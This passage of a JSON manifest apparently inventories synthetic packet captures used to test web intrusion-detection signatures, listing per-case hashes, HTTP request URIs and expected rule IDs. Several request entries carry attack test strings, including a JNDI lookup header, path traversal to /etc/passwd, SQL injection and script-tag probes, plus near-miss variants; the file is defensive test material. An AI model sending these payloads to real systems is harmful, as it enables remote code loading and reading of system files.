+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42009,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c09",
+          "payload_bytes": 152,
+          "payload_sha256": "34c078601fd80bf7a6e97ec542f1bb4e1d467513a1400a0dea6cb1ed90c76d8b",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": [
+            "X-SOC-Marker: ${jndi:ldap://10.77.20.20:1389/synthetic}"
+          ]
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c09",
+      "label_from_prior_manifest": "jndi-header-pattern",
+      "prior_suricata_expected_selected_sid_counts": {
+        "9010040": 1
+      },
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {
+        "9100013": 1
+      },
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c10.synthetic.pcap",
+      "bytes": 975,
+      "sha256": "67b4a32d9acd68b6edab40632181bf4c1fb166736a09f7d0a6c179c2b280573a",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42010,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42010,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42010,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c10&file=../../etc/passwd",
+          "payload_bytes": 117,
+          "payload_sha256": "c89fb758b9511685b338a24dd1089d48b3c5529dc61537eb6569dda4965fb520",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c10",
+      "label_from_prior_manifest": "traversal-and-path-overlap",
+      "prior_suricata_expected_selected_sid_counts": {
+        "9010020": 1,
+        "9010021": 1
+      },
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {
+        "9100012": 1
+      },
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c11.synthetic.pcap",
+      "bytes": 974,
+      "sha256": "1132d2918aa41877232f31d13166511e21964d3bfb542c2ac6937f202382a147",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42011,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42011,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42011,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c11&q=UNIONIZED+SELECT+1",
+          "payload_bytes": 116,
+          "payload_sha256": "44c1e2bd632cbddbfb9585f354876a55864564da3eb3870f68522cdb7a8f210e",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c11",
+      "label_from_prior_manifest": "union-word-boundary-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {
+        "9100010": 1
+      },
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c12.synthetic.pcap",
+      "bytes": 976,
+      "sha256": "021fdb6baf0178b8b9edba9bd13e2eceaf771fa4bc4a1945d826a88912c3e5d4",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42012,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42012,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42012,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c12&q=%27%20OR%20one%3Done",
+          "payload_bytes": 118,
+          "payload_sha256": "6a84dede9a450b1780ee0a30af6cf84961b665eae9ebe2e7dd0f7b58a18e159b",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c12",
+      "label_from_prior_manifest": "boolean-nondigit-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c13.synthetic.pcap",
+      "bytes": 967,
+      "sha256": "9239119a84f6c55e60cc729a601eae1c0a7defcdb1016efda9c3bf374249c65f",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42013,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42013,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42013,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c13&q=%3Cscrip%3E",
+          "payload_bytes": 109,
+          "payload_sha256": "08149c76d5d7736984a9b85e056a9ece4855a083edb6af033f0fad21410b763f",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c13",
+      "label_from_prior_manifest": "truncated-tag-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c14.synthetic.pcap",
+      "bytes": 970,
+      "sha256": "3368aaff670f849712ef009b535ab3c53ac7e0a97cbf3fcabdedf0acb5153c59",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42014,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42014,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42014,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c14&q=onerror_code=1",
+          "payload_bytes": 112,
+          "payload_sha256": "8d5c36bd95cb1b5b6194d6c89cc9c240f2f82ce609e717ad64fd678192e23056",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c14",
+      "label_from_prior_manifest": "handler-suffix-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c15.synthetic.pcap",
+      "bytes": 973,
+      "sha256": "335fb0c01a288d2d034bbdf8d7cde511729560c868cc56008e0df7d2e7cf938a",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42015,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42015,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42015,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c15&file=..;/marker.txt",
+          "payload_bytes": 115,
+          "payload_sha256": "3194ac05753a698ebed260269b0edf4e260195e1bf07dabe4d3d0836ecc7eca4",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c15",
+      "label_from_prior_manifest": "dot-semicolon-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c16.synthetic.pcap",
+      "bytes": 969,
+      "sha256": "0a9ee22d81876f658201c1a181d893e79c0e10e911afbef40e11ad8668cb1934",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42016,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42016,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42016,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c16&file=/etc/passw",
+          "payload_bytes": 111,
+          "payload_sha256": "a953b378438a6b18d16d87ad57b668beb4f995678cd796059ced3fe7127924e8",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c16",
+      "label_from_prior_manifest": "truncated-filename-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/c17.synthetic.pcap",
+      "bytes": 1011,
+      "sha256": "ed1f10c31850f04373c272c584acef8f722206aa8e4258f4704c29b97c703f11",
+      "pcap_records": 10,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 2,
+      "tcp_payload_frames": 2,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42017,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42017,
+          "frames": [
+            6
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42017,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c17",
+          "payload_bytes": 153,
+          "payload_sha256": "0722092d3cd92524540866a189b52de21755ef4450a9d2e711a0a3ccae8a6af1",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": [
+            "X-SOC-Marker: ${jndi:ldapx://10.77.20.20:1389/synthetic}"
+          ]
+        }
+      ],
+      "http_responses": [
+        {
+          "frame": 6,
+          "status_line": "HTTP/1.1 200 OK",
+          "payload_bytes": 86,
+          "body_bytes_in_this_segment": 0
+        }
+      ],
+      "data_provenance": "SYNTHETIC",
+      "provenance_reference": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/preparation-manifest.json",
+      "real_capture": false,
+      "http_response_fabricated": true,
+      "case_id": "c17",
+      "label_from_prior_manifest": "jndi-scheme-near-miss",
+      "prior_suricata_expected_selected_sid_counts": {},
+      "prior_label_is_not_current_native_acceptance": true,
+      "matches_existing_manifest_bytes_sha256": true,
+      "pre_native_selected_payload_semantics_expected_counts": {},
+      "expectation_basis": "Observed single complete request payload against four selected current-source signature content patterns; buffer/profile/native applicability must be validated separately. Never relabel a native mismatch PASS.",
+      "current_native_results": "NOT VERIFIED; no execution in this inventory task"
+    },
+    {
+      "path": "runtime/web-auth-validation-2026-11-25/synthetic-web-catalogue-corpus-01/combined.synthetic.pcap",
+      "bytes": 16193,
+      "sha256": "b9fb9d60d9ed400eff0ccdc2a39860650335bfe1996285f15b3bd168bf596434",
+      "pcap_records": 170,
+      "linktype": 1,
+      "exact_eof": true,
+      "all_records_untruncated": true,
+      "all_ipv4_tcp_checksums_valid": true,
+      "ipv4_fragmentation_present": false,
+      "tcp_syn_frame_count": 34,
+      "tcp_payload_frames": 34,
+      "tcp_payload_frames_by_direction": [
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42001,
+          "destination_port": 80,
+          "frames": [
+            4
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42001,
+          "frames": [
+            6
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42002,
+          "destination_port": 80,
+          "frames": [
+            14
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42002,
+          "frames": [
+            16
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42003,
+          "destination_port": 80,
+          "frames": [
+            24
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42003,
+          "frames": [
+            26
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42004,
+          "destination_port": 80,
+          "frames": [
+            34
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42004,
+          "frames": [
+            36
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42005,
+          "destination_port": 80,
+          "frames": [
+            44
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42005,
+          "frames": [
+            46
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42006,
+          "destination_port": 80,
+          "frames": [
+            54
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42006,
+          "frames": [
+            56
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42007,
+          "destination_port": 80,
+          "frames": [
+            64
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42007,
+          "frames": [
+            66
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42008,
+          "destination_port": 80,
+          "frames": [
+            74
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42008,
+          "frames": [
+            76
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42009,
+          "destination_port": 80,
+          "frames": [
+            84
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42009,
+          "frames": [
+            86
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42010,
+          "destination_port": 80,
+          "frames": [
+            94
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42010,
+          "frames": [
+            96
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42011,
+          "destination_port": 80,
+          "frames": [
+            104
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42011,
+          "frames": [
+            106
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42012,
+          "destination_port": 80,
+          "frames": [
+            114
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42012,
+          "frames": [
+            116
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42013,
+          "destination_port": 80,
+          "frames": [
+            124
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42013,
+          "frames": [
+            126
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42014,
+          "destination_port": 80,
+          "frames": [
+            134
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42014,
+          "frames": [
+            136
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42015,
+          "destination_port": 80,
+          "frames": [
+            144
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42015,
+          "frames": [
+            146
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42016,
+          "destination_port": 80,
+          "frames": [
+            154
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42016,
+          "frames": [
+            156
+          ]
+        },
+        {
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42017,
+          "destination_port": 80,
+          "frames": [
+            164
+          ]
+        },
+        {
+          "source": "10.77.30.20",
+          "destination": "10.77.20.20",
+          "source_port": 80,
+          "destination_port": 42017,
+          "frames": [
+            166
+          ]
+        }
+      ],
+      "exact_same_sequence_payload_duplicate_count": 0,
+      "http_requests": [
+        {
+          "frame": 4,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42001,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c01&q=welcome",
+          "payload_bytes": 105,
+          "payload_sha256": "405790dcf9cdcce102f732ef6c69737a64b6f03c8b956c37fe5c6883238094b7",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 14,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42002,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/docs?case=c02&mode=read-only",
+          "payload_bytes": 114,
+          "payload_sha256": "651974593cee4236b67008b11fefd214b6940bc37296e71ae252b10043069a9c",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 24,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42003,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c03&q=UNION+SELECT+1",
+          "payload_bytes": 112,
+          "payload_sha256": "8190136a6d8924fc00a81d1ac6404ed43beb29ad63c714f81cfed9897d269dcb",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 34,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42004,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c04&q=%27%20OR%201%3D1",
+          "payload_bytes": 114,
+          "payload_sha256": "fb074e17734913b736725a00e627fa23a24081e0997dc2294c244e78c7f3ee8c",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 44,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42005,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c05&q=%3Cscript%3E",
+          "payload_bytes": 110,
+          "payload_sha256": "2075d0e0f16685f05c5d1ec943ab1df7ea018edd6d6004666e2768df48457348",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 54,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42006,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c06&q=onerror=1",
+          "payload_bytes": 107,
+          "payload_sha256": "60473d292dc7ff2100714a563435f681369d344c44437c547a81161e29de69e7",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 64,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42007,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c07&file=../marker.txt",
+          "payload_bytes": 114,
+          "payload_sha256": "0201042c9c50922fab0ddf1c43551ecb896a3e3fb45ac4b7d9f2d33eea02f9bd",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 74,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42008,
+          "destination_port": 80,
+          "method": "HEAD",
+          "uri": "/?case=c08&file=/etc/passwd",
+          "payload_bytes": 112,
+          "payload_sha256": "2073d2c6427a2fd5a3c5b187c9827958b070351c6a7f23d6bed34fecde6ec310",
+          "headers_complete_in_this_segment": true,
+          "body_bytes_in_this_segment": 0,
+          "jndi_marker_headers": []
+        },
+        {
+          "frame": 84,
+          "source": "10.77.20.20",
+          "destination": "10.77.30.20",
+          "source_port": 42009,
+          "destination_port": 80,
+          "method": "HEAD",
